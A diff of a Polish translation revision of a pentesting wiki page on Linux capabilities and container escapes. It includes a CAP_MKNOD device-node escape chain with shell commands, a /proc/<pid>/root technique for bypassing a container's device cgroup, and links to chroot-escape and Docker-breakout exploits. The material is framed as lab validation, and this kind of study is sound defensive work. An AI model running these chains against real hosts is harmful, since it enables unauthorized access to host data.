-Operacje `FS_IOC_GETFLAGS` i `FS_IOC_SETFLAGS` odczytują i aktualizują flagi inode; `FS_IMMUTABLE_FL` to flaga niezmienności, którą ten przykład usuwa.<sup>[[27]](#references)</sup>
+Operacje `FS_IOC_GETFLAGS` i `FS_IOC_SETFLAGS` odczytują i aktualizują flagi i-węzła; `FS_IMMUTABLE_FL` to flaga immutable usuwana w tym przykładzie.<sup>[[27]](#references)</sup>
 
 > [!TIP]
-> Zwróć uwagę, że ten atrybut niezmienności zwykle ustawia się i usuwa za pomocą:
+> Zwróć uwagę, że ten atrybut immutable zwykle ustawia się i usuwa za pomocą:
 >
 > ```bash
 > sudo chattr +i file.txt
@@ -1600,18 +1600,18 @@ Operacje `FS_IOC_GETFLAGS` i `FS_IOC_SETFLAGS` odczytują i aktualizują flagi i
 
 ## CAP_SYS_CHROOT
 
-[**CAP_SYS_CHROOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) umożliwia wykonanie wywołania systemowego `chroot(2)`, co może pozwolić na ucieczkę ze słabo skonstruowanego więzienia `chroot(2)` przy użyciu znanych technik.<sup>[[11]](#references)[[14]](#references)</sup>
+[**CAP_SYS_CHROOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) umożliwia wykonanie wywołania systemowego `chroot(2)`, które może pozwolić na ucieczkę z niewłaściwie skonstruowanego więzienia `chroot(2)` przy użyciu znanych technik.<sup>[[11]](#references)[[14]](#references)</sup>
 
-To **uprawnienie pozwalające na ucieczkę z więzienia chroot, a nie samodzielną ucieczkę z kontenera na hosta**. Nie udostępnia systemu plików hosta ani nie omija jego uprawnień. Jeśli katalog główny hosta jest już zamontowany lub dostępny przez `/proc/<pid>/root`, `chroot()` jedynie ustawia to istniejące drzewo jako katalog główny ścieżek procesu. Niezależnie od tego zmiana przestrzeni nazw montowań za pomocą `setns(2)` wymaga zarówno `CAP_SYS_CHROOT`, jak i `CAP_SYS_ADMIN` w przestrzeni nazw użytkownika wywołującego, a także `CAP_SYS_ADMIN` w przestrzeni nazw użytkownika będącej właścicielem docelowej przestrzeni nazw montowań.<sup>[[14]](#references)</sup>
+To możliwość **ucieczki z więzienia chroot, a nie samodzielna ucieczka z kontenera na hosta**. Nie udostępnia ona systemu plików hosta ani nie omija jego uprawnień. Jeśli główny system plików hosta jest już zamontowany lub dostępny przez `/proc/<pid>/root`, `chroot()` jedynie ustawia istniejące drzewo jako katalog główny ścieżek procesu. Zmiana przestrzeni nazw montowań za pomocą `setns(2)` wymaga ponadto zarówno `CAP_SYS_CHROOT`, jak i `CAP_SYS_ADMIN` w przestrzeni nazw użytkowników wywołującego, a także `CAP_SYS_ADMIN` w przestrzeni nazw użytkowników będącej właścicielem docelowej przestrzeni nazw montowań.<sup>[[14]](#references)</sup>
 
 - [Jak wydostać się z różnych rozwiązań chroot](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf).<sup>[[11]](#references)</sup>
 - [chw00t: narzędzie do ucieczki z chroot](https://github.com/earthquake/chw00t/)
 
 ## CAP_SYS_BOOT
 
-[**CAP_SYS_BOOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) umożliwia wykonanie wywołania systemowego `reboot(2)` w celu ponownego uruchomienia systemu, w tym poleceń takich jak `LINUX_REBOOT_CMD_RESTART2`; umożliwia też użycie `kexec_load(2)` oraz, od wersji Linux 3.17, `kexec_file_load(2)` do załadowania odpowiednio nowego lub podpisanego jądra awaryjnego.<sup>[[14]](#references)</sup>
+[**CAP_SYS_BOOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) umożliwia wykonanie wywołania systemowego `reboot(2)` w celu ponownego uruchomienia systemu, w tym użycie poleceń takich jak `LINUX_REBOOT_CMD_RESTART2`; umożliwia też użycie `kexec_load(2)` oraz, od Linuksa 3.17, `kexec_file_load(2)` do załadowania odpowiednio nowych lub podpisanych jąder awaryjnych.<sup>[[14]](#references)</sup>
 
-W prywatnej przestrzeni nazw PID obsługiwane żądanie `reboot()` kończy działanie procesu init tej przestrzeni nazw zamiast ponownie uruchamiać hosta. Wpływ na ponowne uruchomienie hosta wymaga więc początkowej przestrzeni nazw PID, zwykle poprzez współdzielenie PID hosta. Przejęcie systemu za pomocą kexec wymaga dodatkowo zgodnego obrazu, dostępnego wywołania systemowego oraz liberalnej polityki lockdown i weryfikacji podpisów. Nie uruchamiaj żadnej z tych operacji na współdzielonym hoście tylko po to, by sprawdzić to uprawnienie:
+W prywatnej przestrzeni nazw PID obsługiwane żądanie `reboot()` kończy działanie procesu init tej przestrzeni nazw, zamiast ponownie uruchamiać hosta. Wpływ w postaci ponownego uruchomienia hosta wymaga zatem początkowej przestrzeni nazw PID, zwykle przez współdzielenie PID hosta. Przejęcie systemu za pomocą kexec wymaga dodatkowo zgodnego obrazu, dostępnego wywołania systemowego oraz niewymagających rygorystycznych zabezpieczeń zasad blokady i weryfikacji podpisu. Nie uruchamiaj żadnej z tych operacji na współdzielonym hoście wyłącznie po to, by sprawdzić możliwości:
 
 ```bash
 capsh --print | grep cap_sys_boot
@@ -1622,30 +1622,30 @@ cat /sys/kernel/security/lockdown 2>/dev/null
 
 ## CAP_SYSLOG
 
-[**CAP_SYSLOG**](https://man7.org/linux/man-pages/man7/capabilities.7.html) została wydzielona z szerszej **CAP_SYS_ADMIN** w Linuksie 2.6.37, aby przyznać możliwość używania wywołania `syslog(2)`. Ta capability umożliwia wyświetlanie adresów jądra za pośrednictwem `/proc` i podobnych interfejsów, gdy ustawienie `kptr_restrict` ma wartość 1 i kontroluje ujawnianie adresów jądra. Od Linuksa 2.6.39 domyślną wartością `kptr_restrict` jest 0, co oznacza, że adresy jądra są ujawniane, choć ze względów bezpieczeństwa wiele dystrybucji ustawia tę wartość na 1 (ukrywanie adresów przed wszystkimi poza uid 0) lub 2 (zawsze ukrywaj adresy).<sup>[[14]](#references)</sup>
+[**CAP_SYSLOG**](https://man7.org/linux/man-pages/man7/capabilities.7.html) wyodrębniono z szerszego uprawnienia **CAP_SYS_ADMIN** w Linuksie 2.6.37, aby przyznać możliwość korzystania z wywołania `syslog(2)`. To uprawnienie umożliwia wyświetlanie adresów jądra za pośrednictwem `/proc` i podobnych interfejsów, gdy ustawienie `kptr_restrict` ma wartość 1; ustawienie to kontroluje ujawnianie adresów jądra. Od Linuksa 2.6.39 domyślną wartością `kptr_restrict` jest 0, co oznacza, że adresy jądra są ujawniane, choć wiele dystrybucji ze względów bezpieczeństwa ustawia tę wartość na 1 (ukrywanie adresów z wyjątkiem użytkownika o UID 0) lub 2 (zawsze ukrywaj adresy).<sup>[[14]](#references)</sup>
 
-Ponadto **CAP_SYSLOG** umożliwia dostęp do wyjścia `dmesg`, gdy `dmesg_restrict` ma wartość 1. Mimo tych zmian **CAP_SYS_ADMIN** zachowuje możliwość wykonywania operacji `syslog` ze względu na historyczne uwarunkowania.<sup>[[14]](#references)</sup>
+Ponadto **CAP_SYSLOG** umożliwia dostęp do danych wyjściowych `dmesg`, gdy `dmesg_restrict` ma wartość 1. Mimo tych zmian **CAP_SYS_ADMIN** zachowuje możliwość wykonywania operacji `syslog` ze względu na historyczne uwarunkowania.<sup>[[14]](#references)</sup>
 
 ## CAP_MKNOD
 
-[**CAP_MKNOD**](https://man7.org/linux/man-pages/man7/capabilities.7.html) rozszerza funkcjonalność wywołania systemowego `mknod` poza tworzenie zwykłych plików, FIFO (potoków nazwanych) lub gniazd domeny UNIX. Umożliwia w szczególności tworzenie plików specjalnych, takich jak:<sup>[[14]](#references)</sup>
+[**CAP_MKNOD**](https://man7.org/linux/man-pages/man7/capabilities.7.html) rozszerza działanie wywołania systemowego `mknod` poza tworzenie zwykłych plików, potoków FIFO (nazwanych potoków) czy gniazd domeny UNIX. Umożliwia w szczególności tworzenie plików specjalnych, w tym:<sup>[[14]](#references)</sup>
 
-- **S_IFCHR**: specjalne pliki znakowe, czyli urządzenia takie jak terminale.
-- **S_IFBLK**: specjalne pliki blokowe, czyli urządzenia takie jak dyski.
+- **S_IFCHR**: pliki specjalne znakowe, czyli urządzenia takie jak terminale.
+- **S_IFBLK**: pliki specjalne blokowe, czyli urządzenia takie jak dyski.
 
-Ta capability jest przydatna dla procesów, które muszą tworzyć pliki urządzeń, w tym urządzeń znakowych lub blokowych.<sup>[[14]](#references)</sup>
+To uprawnienie jest przydatne w przypadku procesów, które muszą tworzyć pliki urządzeń, w tym urządzeń znakowych lub blokowych.<sup>[[14]](#references)</sup>
 
-Jest uwzględniona w udokumentowanym domyślnym zestawie capabilities Dockera; sprawdź faktyczną konfigurację środowiska uruchomieniowego, zamiast zakładać, że każde wdrożenie korzysta z tych samych ustawień domyślnych ([domyślna lista capabilities Moby](https://github.com/moby/moby/blob/master/oci/caps/defaults.go#L6-L19)).<sup>[[19]](#references)</sup>
+Jest uwzględnione w udokumentowanym domyślnym zestawie uprawnień Dockera; należy zweryfikować rzeczywistą konfigurację środowiska uruchomieniowego, zamiast zakładać, że każde wdrożenie korzysta z tych samych ustawień domyślnych ([domyślna lista uprawnień Moby](https://github.com/moby/moby/blob/master/oci/caps/defaults.go#L6-L19)).<sup>[[19]](#references)</sup>
 
-W przypadku container escape `CAP_MKNOD` może utworzyć brakujący uchwyt do rzeczywistego urządzenia hosta, ale **nie** tworzy samego urządzenia i **nie** omija device cgroup. Pełny łańcuch wymaga:
+W przypadku ucieczki z kontenera `CAP_MKNOD` może utworzyć brakujący uchwyt do rzeczywistego urządzenia hosta, ale **nie** tworzy samego urządzenia i **nie** omija ograniczeń cgroup urządzeń. Do skompletowania całego łańcucha potrzebne są:
 
-1. Efektywnej `CAP_MKNOD` w początkowej przestrzeni nazw użytkowników, ponieważ tworzenie urządzeń nie jest namespacowane.
-2. Prawidłowego typu blokowego lub znakowego oraz numerów głównych/podrzędnych rzeczywistego urządzenia hosta.
-3. Zezwolenia device cgroup na otwarcie tego urządzenia.
-4. Czytnika obsługującego dany system plików albo `CAP_SYS_ADMIN` do zamontowania systemu plików na urządzeniu blokowym.
-5. Uprawnień systemu plików i LSM do utworzenia i używania węzła.
+1. Aktywne `CAP_MKNOD` w początkowej przestrzeni nazw użytkowników, ponieważ tworzenie urządzeń nie podlega izolacji przez przestrzenie nazw.
+2. Prawidłowy typ urządzenia blokowego lub znakowego oraz numery główny i poboczny rzeczywistego urządzenia hosta.
+3. Uprawnienie cgroup urządzeń do otwarcia tego urządzenia.
+4. Czytnik obsługujący dany system plików albo `CAP_SYS_ADMIN` do zamontowania systemu plików blokowego.
+5. Uprawnienia systemu plików i LSM do utworzenia i używania węzła.
 
-W przypadku laboratoryjnego urządzenia blokowego z systemem plików z rodziny ext, którego rzeczywiste numery główny/podrzędny to `252:1`, walidacja tylko do odczytu wygląda następująco:
+W przypadku laboratoryjnego urządzenia blokowego z rodziny ext, którego rzeczywiste numery główny i poboczny to `252:1`, walidacja tylko do odczytu wygląda następująco:
 
 ```bash
 mknod /dev/ht-node-root b 252 1
@@ -1654,11 +1654,11 @@ debugfs -R 'cat /etc/hostname' /dev/ht-node-root
 rm /dev/ht-node-root
 ```
 
-Zastąp numery wartościami podanymi przez `/sys/class/block/<device>/dev`. Jeśli utworzenie węzła się powiedzie, ale jego otwarcie zwróci `Operation not permitted`, dostęp nadal blokuje device cgroup. To normalny wynik w kontenerze, który ma jedynie domyślne `CAP_MKNOD` Dockera, bez jawnego zezwolenia na urządzenie.
+Zastąp numery wartościami zgłoszonymi przez `/sys/class/block/<device>/dev`. Jeśli utworzenie węzła się powiedzie, ale próba jego otwarcia zwróci `Operation not permitted`, cgroup urządzeń nadal blokuje dostęp. Jest to normalny wynik w kontenerze, który ma jedynie domyślną wartość `CAP_MKNOD` Dockera, bez jawnego zezwolenia na dostęp do urządzenia.
 
-Istnieje również odrębna technika **lokalnego podniesienia uprawnień wymagająca dwóch punktów zaczepienia**, której nie należy mylić z bezpośrednim dostępem kontenera do urządzenia. Proces root w kontenerze współdzielącym początkową przestrzeń nazw użytkowników może utworzyć węzeł urządzenia blokowego, a nieuprzywilejowana powłoka na hoście, mająca zgodny UID, może otworzyć ten węzeł przez `/proc/<container-pid>/root`. Otwarcie jest wtedy sprawdzane w cgroup powłoki hosta, więc odmowa dostępu przez device cgroup kontenera nie chroni już urządzenia.<sup>[[7]](#references)</sup>
+Istnieje również odrębna technika **eskalacji uprawnień lokalnie z dwoma punktami zaczepienia** , której nie należy mylić z bezpośrednim dostępem kontenera do urządzenia. Proces root w kontenerze współdzielącym początkową przestrzeń nazw użytkowników może utworzyć węzeł urządzenia blokowego, a nieuprzywilejowana powłoka na hoście z pasującym UID otworzyć ten węzeł za pośrednictwem `/proc/<container-pid>/root`. Otwarcie jest wtedy oceniane w cgroup powłoki hosta, więc odmowa dostępu przez cgroup urządzeń kontenera nie chroni już urządzenia.<sup>[[7]](#references)</sup>
 
-W kontenerze utwórz węzeł i pozostaw uruchomiony proces z UID istniejącego punktu zaczepienia na hoście:
+W kontenerze utwórz węzeł i pozostaw działający proces z UID istniejącego punktu zaczepienia na hoście:
 
 ```bash
 host_uid=1000 # Replace with the UID of the existing unprivileged host shell.
@@ -1673,7 +1673,7 @@ fi
 su -s /bin/sh "$bridge_user" -c 'sleep 600'
 ```
 
-Z istniejącej powłoki hosta działającej z tym UID zidentyfikuj PID hosta uśpionego procesu kontenera i użyj jego procfs root jako ścieżki do urządzenia:
+W istniejącej powłoce hosta z tym UID ustal PID hosta śpiącego procesu kontenera i użyj jego katalogu root w procfs jako ścieżki do urządzenia:
 
 ```bash
 container_pid=<host-pid-of-the-matching-uid-process>
@@ -1681,42 +1681,42 @@ stat "/proc/${container_pid}/root/dev/ht-node-root"
 debugfs -R 'cat /etc/hostname' "/proc/${container_pid}/root/dev/ht-node-root"
 ```
 
-Ten łańcuch wymaga obu footholdów, przestrzeni nazw użytkowników z mapowaniem identity lub współdzielonej, uprawnień do przechodzenia przez `/proc/<pid>/root` procesu docelowego, rzeczywistego urządzenia z prawidłowymi numerami major/minor oraz zewnętrznego cgroup, który zezwala na otwarcie. `hidepid`, reguły dostępu ptrace, LSM, niezgodność systemu plików lub remapowanie przestrzeni nazw użytkowników mogą go przerwać. Historyczna technika jest cenna właśnie dlatego, że wyjaśnia, jak `/proc/<pid>/root` może ominąć ograniczenie device cgroup *kontenera*; nie oznacza to, że samo `CAP_MKNOD` pozwala uciec z normalnie izolowanego kontenera.<sup>[[7]](#references)</sup>
+Ten łańcuch wymaga obu punktów zaczepienia, przestrzeni nazw użytkowników z mapowaniem tożsamości lub współdzielonej przestrzeni nazw, uprawnienia do przejścia przez docelowy `/proc/<pid>/root`, rzeczywistego urządzenia z prawidłowymi numerami głównym i pobocznym oraz zewnętrznej cgroup zezwalającej na otwarcie. `hidepid`, reguły dostępu ptrace, LSM, niezgodność systemu plików lub remapowanie przestrzeni nazw użytkowników mogą przerwać ten łańcuch. Historyczna technika jest cenna właśnie dlatego, że wyjaśnia, jak `/proc/<pid>/root` może ominąć ograniczenie cgroup urządzeń *kontenera* ; nie oznacza to, że samo `CAP_MKNOD` pozwala uciec z normalnie odizolowanego kontenera.<sup>[[7]](#references)</sup>
 
 ### CAP_SETPCAP
 
-W aktualnych jądrach Linux obsługujących capabilities plików **`CAP_SETPCAP`** pozwala wątkowi dodać capabilities ze swojego bounding set do inheritable set, usunąć capabilities ze swojego bounding set oraz zmienić securebits. Nie pozwala procesowi dowolnie nadawać capabilities innym procesom; takie zachowanie dotyczy wyłącznie jąder sprzed wersji 2.6.25, które nie obsługiwały capabilities plików.<sup>[[14]](#references)</sup>
+We współczesnych jądrach Linuksa obsługujących capabilities plików **`CAP_SETPCAP`** pozwala wątkowi dodawać do swojego zbioru inheritable capabilities ze zbioru bounding, usuwać capabilities ze zbioru bounding oraz zmieniać swoje securebits. Nie pozwala procesowi dowolnie przyznawać capabilities innemu procesowi; takie zachowanie dotyczy wyłącznie jąder sprzed wersji 2.6.25, które nie obsługują capabilities plików.<sup>[[14]](#references)</sup>
 
-Wywołanie systemowe `capset()` może zmieniać własne zbiory effective, permitted i inheritable wątku, ale nowy zbiór permitted nie może zawierać capabilities spoza istniejącego zbioru permitted, a zmiany zbioru inheritable nadal podlegają ograniczeniom jądra.<sup>[[14]](#references)</sup>
+Wywołanie systemowe `capset()` może zmienić własne zbiory effective, permitted i inheritable wątku, ale nowy zbiór permitted nie może zawierać capabilities spoza istniejącego zbioru permitted, a aktualizacje inheritable nadal podlegają ograniczeniom jądra.<sup>[[14]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [AttackDefense (Pentester Academy) - laboratoria eskalacji uprawnień z użyciem Linux capabilities](https://attackdefense.pentesteracademy.com)
-- [2] [Hacker's Grimoire - eskalacja uprawnień w Linux](https://vulp3cula.gitbook.io/hackers-grimoire/post-exploitation/privesc-linux)
-- [3] [Podstawy kontenerów Linux: capabilities](https://www.schutzwerk.com/en/43/posts/linux_container_capabilities/)
-- [4] [Linux capabilities 101](https://linux-audit.com/linux-capabilities-101/)
-- [5] [Wykorzystanie Linux capabilities](https://www.linuxjournal.com/article/5737)
-- [6] [Nadmierne capabilities](https://0xn3va.gitbook.io/cheat-sheets/container/escaping/excessive-capabilities#cap_sys_module)
-- [7] [Nadużywanie dostępu do przestrzeni nazw montowań przez /proc/pid/root](https://labs.reversec.com/posts/2020/06/abusing-access-to-mount-namespaces-through-procpidroot)
-- [8] [Linux Capabilities: dlaczego istnieją i jak działają](https://blog.container-solutions.com/linux-capabilities-why-they-exist-and-how-they-work)
-- [9] [Zrozumieć capabilities w Linux](https://blog.ploetzli.ch/2014/understanding-linux-capabilities/)
-- [10] [PoC obejścia seccomp, jeśli ptrace jest dozwolone](https://gist.github.com/thejh/8346f47e359adecd1d53)
+- [1] [AttackDefense (Pentester Academy) — laboratoria eskalacji uprawnień z capabilities w Linuksie](https://attackdefense.pentesteracademy.com)
+- [2] [Grimoire hakera — eskalacja uprawnień w Linuksie](https://vulp3cula.gitbook.io/hackers-grimoire/post-exploitation/privesc-linux)
+- [3] [Podstawy kontenerów Linuksa: capabilities](https://www.schutzwerk.com/en/43/posts/linux_container_capabilities/)
+- [4] [Capabilities w Linuksie — podstawy](https://linux-audit.com/linux-capabilities-101/)
+- [5] [Wykorzystanie capabilities w Linuksie](https://www.linuxjournal.com/article/5737)
+- [6] [Nadmierne uprawnienia](https://0xn3va.gitbook.io/cheat-sheets/container/escaping/excessive-capabilities#cap_sys_module)
+- [7] [Nadużywanie dostępu do przestrzeni nazw montowania przez /proc/pid/root](https://labs.reversec.com/posts/2020/06/abusing-access-to-mount-namespaces-through-procpidroot)
+- [8] [Uprawnienia w Linuksie: dlaczego istnieją i jak działają](https://blog.container-solutions.com/linux-capabilities-why-they-exist-and-how-they-work)
+- [9] [Zrozumieć uprawnienia w Linuksie](https://blog.ploetzli.ch/2014/understanding-linux-capabilities/)
+- [10] [PoC obejścia seccomp przy dozwolonym ptrace](https://gist.github.com/thejh/8346f47e359adecd1d53)
 - [11] [Jak wydostać się z różnych rozwiązań chroot](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf)
-- [12] [shocker.c - oryginalny exploit CAP_DAC_READ_SEARCH do ucieczki z Docker autorstwa Sebastiana Krahmera](http://stealth.openwall.net/xSports/shocker.c)
-- [13] [Analiza exploita do ucieczki z Docker](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)
-- [14] [capabilities(7) - strona podręcznika Linux](https://man7.org/linux/man-pages/man7/capabilities.7.html)
-- [15] [proc_pid_status(5) - strona podręcznika Linux](https://man7.org/linux/man-pages/man5/proc_pid_status.5.html)
-- [16] [pam_cap(8) - strona podręcznika Linux](https://man7.org/linux/man-pages/man8/pam_cap.8.html)
-- [17] [capability.conf(5) - strona podręcznika Ubuntu](https://manpages.ubuntu.com/manpages/bionic/man5/capability.conf.5.html)
-- [18] [systemd.exec(5) - strona podręcznika Linux](https://man7.org/linux/man-pages/man5/systemd.exec.5.html)
-- [19] [Uruchamianie kontenerów - dokumentacja Docker](https://docs.docker.com/engine/containers/run/)
-- [20] [docker container run - dokumentacja Docker](https://docs.docker.com/reference/cli/docker/container/run)
-- [21] [cap_text_formats(7) - strona podręcznika Linux](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html)
-- [22] [getpcaps(8) - strona podręcznika Linux](https://man7.org/linux/man-pages/man8/getpcaps.8.html)
-- [23] [getcap(8) - strona podręcznika Linux](https://man7.org/linux/man-pages/man8/getcap.8.html)
+- [12] [shocker.c — oryginalny exploit umożliwiający ucieczkę z Dockera z użyciem CAP_DAC_READ_SEARCH autorstwa Sebastiana Krahmera](http://stealth.openwall.net/xSports/shocker.c)
+- [13] [Docker breakout exploit analysis](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)
+- [14] [capabilities(7) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man7/capabilities.7.html)
+- [15] [proc_pid_status(5) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man5/proc_pid_status.5.html)
+- [16] [pam_cap(8) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man8/pam_cap.8.html)
+- [17] [capability.conf(5) — strona podręcznika Ubuntu](https://manpages.ubuntu.com/manpages/bionic/man5/capability.conf.5.html)
+- [18] [systemd.exec(5) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man5/systemd.exec.5.html)
+- [19] [Uruchamianie kontenerów — dokumentacja Dockera](https://docs.docker.com/engine/containers/run/)
+- [20] [docker container run - Docker Docs](https://docs.docker.com/reference/cli/docker/container/run)
+- [21] [cap_text_formats(7) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html)
+- [22] [getpcaps(8) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man8/getpcaps.8.html)
+- [23] [getcap(8) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man8/getcap.8.html)
 - [24] [amicontained](https://github.com/genuinetools/amicontained)
-- [25] [setcap(8) - strona podręcznika Linux](https://man7.org/linux/man-pages/man8/setcap.8.html)
-- [26] [capsh(1) - strona podręcznika Linux](https://man7.org/linux/man-pages/man1/capsh.1.html)
-- [27] [ioctl_iflags(2) - strona podręcznika Linux](https://man7.org/linux/man-pages/man2/ioctl_iflags.2.html)
+- [25] [setcap(8) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man8/setcap.8.html)
+- [26] [capsh(1) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man1/capsh.1.html)
+- [27] [ioctl_iflags(2) — strona podręcznika Linuksa](https://man7.org/linux/man-pages/man2/ioctl_iflags.2.html)
 
 {{#include ../../banners/hacktricks-training.md}}
